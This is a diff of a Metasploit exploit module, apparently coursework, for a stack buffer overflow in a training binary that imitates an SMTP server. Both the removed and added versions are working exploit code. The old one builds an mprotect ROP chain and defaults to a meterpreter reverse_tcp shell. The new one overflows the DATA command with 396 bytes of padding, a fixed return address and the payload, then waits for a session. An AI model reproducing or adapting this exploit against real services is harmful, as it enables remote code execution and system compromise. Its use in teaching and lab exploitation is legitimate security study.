@@ -3,47 +3,58 @@ class MetasploitModule < Msf::Exploit::Remote
 
   include Msf::Exploit::Remote::Tcp
 
-  OFFSET   = 396
-  MPROTECT = 0x0807eca0
-  READ     = 0x0807d730
-  POP3RET  = 0x0807fbfc
-  BSSPAGE  = 0x08110000
-  BSSSC    = 0x08110800
-  PAGELEN  = 0x1000
-  PROT     = 7
-  SCLEN    = 0x400
-
   def initialize(info = {})
     super(update_info(info,
-      'Name'    => 'SMTP Buffer Overflow ret2mprotect (Equipo 09) - local',
-      'Author'  => ['Equipo 09'],
-      'License' => MSF_LICENSE,
-      'Platform' => 'linux',
-      'Arch'    => ARCH_X86,
-      'Payload' => { 'Space' => SCLEN, 'BadChars' => '' },
+      'Name'           => 'SMTP Fake Binary Buffer Overflow',
+      'Description'    => %q{
+        Desbordamiento de buffer en un binario que simula SMTP.
+      },
+      'Author'         => ['Leyre Ortiz y Eduardo Muñoz'],
+      'License'        => MSF_LICENSE,
+      'Platform'       => 'linux',
+      'Arch'           => ARCH_X86,
+      'Targets'        => [
+        [ 'Linux x86 (execute_cmd)', { 'Ret' => 0x08049ca4 } ]
+      ],
+      'Payload'        => {
+        'BadChars' => "\x00\x0a\x0d",
+        'Space'    => 2000,
+      },
       'DefaultOptions' => {
-        'PAYLOAD'  => 'linux/x86/meterpreter/reverse_tcp',
-        'LHOST'    => '127.0.0.1',
-        'WfsDelay' => 10
-      }
+        'EXITFUNC' => 'thread',
+        'PrependSetuid' => true,
+      },
+      'DisclosureDate' => '2026-12-09',
+      'DefaultTarget'  => 0
     ))
-    register_options([ Opt::RHOST('127.0.0.1'), Opt::RPORT(4209) ])
+
+    register_options([
+      Opt::RPORT(4209)
+    ])
   end
 
   def exploit
-    rop = [ MPROTECT, POP3RET, BSSPAGE, PAGELEN, PROT,
-            READ,     POP3RET, 0,       BSSSC,   SCLEN,
-            BSSSC ].pack('V*')
-
     connect
-    ['MAIL FROM: a', 'RCPT TO: b', 'DATA'].each do |cmd|
-      sock.put(cmd + "\n")
-      sock.get_once(-1, 3)
-    end
 
-    sock.put('A' * OFFSET + rop + "\n.\n")
-    Rex.sleep(0.5)
-    sock.put(payload.encoded)
+    buf = payload.encoded
+
+    buffer = "A" * 396
+    buffer << [target.ret].pack('V')
+    buffer << buf
+
+    print_status("Conectando a #{rhost}:#{rport}...")
+
+    sock.put("MAIL FROM: DIDDY\r\n")
+    sock.put("RCPT TO: KONG\r\n")
+    sock.put("DATA\r\n")
+
+    sock.put(buffer + "\r\n")
+
+    sock.put(".\r\n")
+
+    print_status("Payload enviado. Esperando sesión...")
+
     handler
+    disconnect
   end
 end
